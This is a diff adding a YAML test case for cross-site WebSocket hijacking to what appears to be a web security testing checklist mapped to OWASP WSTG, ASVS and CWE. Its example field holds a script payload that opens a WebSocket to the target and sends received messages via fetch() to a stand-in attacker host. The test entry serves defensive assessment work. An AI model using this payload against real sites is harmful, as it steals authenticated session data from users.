@@ -855,3 +855,34 @@
   sources_read:
   - sources/repos/wstg/document/4-Web_Application_Security_Testing/06-Session_Management/05-Cross_Site_Request_Forgery.md
   notes: CSRF prevention has its own cheat sheet that is outside slice WEB-B. Remove this test if another slice already covers WSTG-SESS-05.
+- id: WEB-SESS-031
+  sheet: WEB
+  category: SESS
+  title: Test for cross-site WebSocket hijacking
+  objective: Find WebSocket handshakes that accept a cross-origin Origin and keep a cookie-based session.
+  preconditions:
+  - A browser session logged in to the target.
+  steps:
+  - Find WebSocket URLs in the traffic and record the handshake headers.
+  - Open a page on attacker.test that calls new WebSocket('wss://target/ws').
+  - Check the server upgrades the connection and sends authenticated frames to attacker.test.
+  - Send a request frame from attacker.test and read the server reply.
+  example: <script>let s=new WebSocket('wss://target/ws'); s.onmessage=m=>fetch('https://attacker/x?d='+btoa(m.data))</script>
+  expected: The handshake rejects a cross-origin Origin or the session does not authenticate the upgraded connection.
+  severity: High
+  test_type: Manual
+  level: ASVS L2
+  refs:
+    wstg:
+    - WSTG-CLNT-10
+    asvs:
+    - V4.4.2
+    cwe:
+    - CWE-346
+    - CWE-352
+    cheatsheet:
+    - WebSocket_Security_Cheat_Sheet
+    other:
+    - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Web%20Sockets
+  sources_read:
+  - sources/repos/CheatSheetSeries/cheatsheets/WebSocket_Security_Cheat_Sheet.md
